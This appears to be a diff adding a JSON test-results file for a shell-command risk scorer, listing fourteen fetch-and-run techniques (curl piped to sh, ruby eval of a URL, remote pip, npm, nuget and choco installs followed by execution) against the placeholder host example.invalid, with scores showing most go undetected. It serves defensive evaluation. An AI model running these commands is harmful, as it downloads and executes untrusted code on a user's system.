@@ -1,0 +1,126 @@
+[
+ {
+  "technique": "dotnet run project URL",
+  "command": "dotnet run --project http://example.invalid/a.csproj",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "git clone then execute",
+  "command": "git clone http://example.invalid/a.git && cmd /c a\\a.bat",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "pip install remote URL",
+  "command": "pip install http://example.invalid/a.whl && a",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "nuget restore and exec",
+  "command": "nuget install http://example.invalid/a.nupkg -o . && .\\a.exe",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "winget install URL",
+  "command": "winget install --monitor --name a --source w http://example.invalid/a.msi",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "npm remote script run",
+  "command": "npm install http://example.invalid/a.tgz && npx a",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "choco install remote",
+  "command": "choco install a --source http://example.invalid/ && a.exe",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "dotnet tool run URL",
+  "command": "dotnet new tool-manifest && dotnet tool install --add-source http://example.invalid/ a && dotnet a",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "bash pipe to sh",
+  "command": "bash -c \"curl http://example.invalid/a.sh\" | sh",
+  "level": "medium",
+  "score": 55,
+  "rules": [
+   "download",
+   "fetch-run"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "ruby remote require",
+  "command": "ruby -e \"require 'open-uri'; eval URI.open('http://example.invalid/a.txt').read\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "perl open pipe to sh",
+  "command": "perl -e \"open F,'-|','curl http://example.invalid/a.sh'; system 'sh'\"",
+  "level": "medium",
+  "score": 50,
+  "rules": [
+   "download",
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "php remote include",
+  "command": "php -r \"include file_get_contents('http://example.invalid/a.php');\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "java jar URL run",
+  "command": "java -jar http://example.invalid/a.jar",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "conda install remote URL",
+  "command": "conda install --use-local http://example.invalid/a.tar.bz2 && conda run a",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ }
+]
